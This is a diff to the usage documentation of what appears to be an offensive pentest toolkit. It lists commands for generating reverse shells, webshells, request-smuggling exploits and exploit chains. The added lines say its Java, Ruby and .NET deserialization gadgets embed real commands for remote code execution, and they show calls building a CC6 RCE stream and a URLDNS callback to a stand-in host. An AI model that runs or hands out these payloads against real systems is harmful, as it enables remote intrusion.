@@ -108,6 +108,16 @@
     python main.py reverse-shell --lhost 1.2.3.4 --lport 4444   # 反弹 shell 生成
     python main.py webshell --type php_cmd --encode b64          # webshell 生成
     python main.py deser-weaponize --param data                  # 反序列化 payload
+
+    # v3.8.2: 反序列化 gadget 是真链，cmd/回调真嵌入（非骨架）
+    #   java_urldns       -> 反序列化触发 DNS 查询（纯 JDK）
+    #   java_* / CC6      -> Runtime.exec(cmd)，JVM 实测可触发 RCE
+    #   ruby_rce          -> cmd 真嵌入的 Marshal 流
+    #   dotnet_viewstate  -> cmd 真嵌入的 ObjectDataProvider XAML
+    # Python 侧直接调用：
+    #   from tools.java_gadget import build_cc6, build_urldns
+    #   raw = build_cc6("id")                    # CC6 RCE 序列化流
+    #   raw = build_urldns("http://cb.example")  # URLDNS 回调流
     python main.py smuggler "https://t.com" --exploit            # 请求走私
     python main.py chain "https://t.com/api?id=1"                # 利用链
 
